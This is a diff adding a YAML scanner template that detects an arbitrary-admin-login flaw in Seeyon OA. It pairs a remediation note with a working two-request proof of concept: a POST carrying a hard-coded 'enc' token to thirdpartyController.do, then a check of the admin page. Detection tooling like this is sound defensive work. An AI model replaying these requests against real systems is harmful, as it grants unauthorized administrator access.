@@ -1,0 +1,91 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0517
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /seeyon/thirdpartyController.do
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: method=access&enc=TT5uZnR0YmhmL21qb2wvZXBkL2dwbWVmcy9wcWZvJ04%2BLjgzODQxNDMxMjQzNDU4NTkyNzknVT4zNjk0NzI5NDo3MjU4&clientPath=127.0.0.1
+    AdditionalParams: ""
+    Remark: 携带固定 enc 令牌调用 access 方法，建立管理员会话（Cookie 由引擎自动携带）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /seeyon/main.do
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 携带建立的管理会话访问后台主页，验证是否进入管理界面
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: 1
+    Target: body
+    Condition: equals
+    Content: "200"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: regex
+    ResponseIndex: 1
+    Target: body
+    Condition: not_match
+    Content: (?i)(user-login|login\.jsp|login\.do|window\.location.*login)
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-798
+CvssScore: "9.8"
+Fingerprint: Seeyon
+Lang:
+  - java
+Tech:
+  - seeyon
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 致远OA thirdpartyController.do 任意管理员登录
+    Description: |-
+      致远 OA 的 /seeyon/thirdpartyController.do 接口存在固定 enc 令牌（第三方接入密钥泄露/
+      硬编码）：携带该 enc 调用 method=access 即以管理员身份建立会话，随后访问后台无需口令。
+      （**会话建立 + 后台可达**）：第 1 步 POST（固定 enc）建立会话，第 2 步 GET /seeyon/main.do
+      返回 200 且不含登录跳转特征即判定。已知边界：管理主页含 login 字样（退出按钮）会漏判——判据为
+      "非登录跳转"，属保守判定；enc 为公开已知值，命中后应立即更换第三方接入密钥。
+    Solution: 升级致远 OA 到官方修复版本并更换第三方接入密钥（enc）；审计后台登录日志；thirdpartyController 限制来源 IP。
+    AffectedProducts: 致远 OA A6/A8/V5（seeyon）
+  en:
+    Name: Seeyon OA thirdpartyController.do Arbitrary Admin Login
+    Description: |-
+      The /seeyon/thirdpartyController.do endpoint of Seeyon OA carries a fixed enc token
+      (disclosed/hard-coded third-party key): calling method=access with it establishes an administrator session,
+      after which the backend needs no password.
+      Judgment basis (**session + backend reachability**): step 1 POST (fixed enc) establishes the session;
+      step 2 GET /seeyon/main.do returning 200 without login-redirect signatures confirms it. Known limitations:
+      an admin homepage containing the word login (logout buttons) causes misses — the "no login redirect"
+      criterion is conservative; the enc value is publicly known — rotate the third-party key immediately after a
+      hit.
+    Solution: Upgrade Seeyon OA to the official fixed version and rotate the third-party access key (enc); audit backend login logs; restrict thirdpartyController by source IP.
+    AffectedProducts: Seeyon OA A6/A8/V5 (seeyon)
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
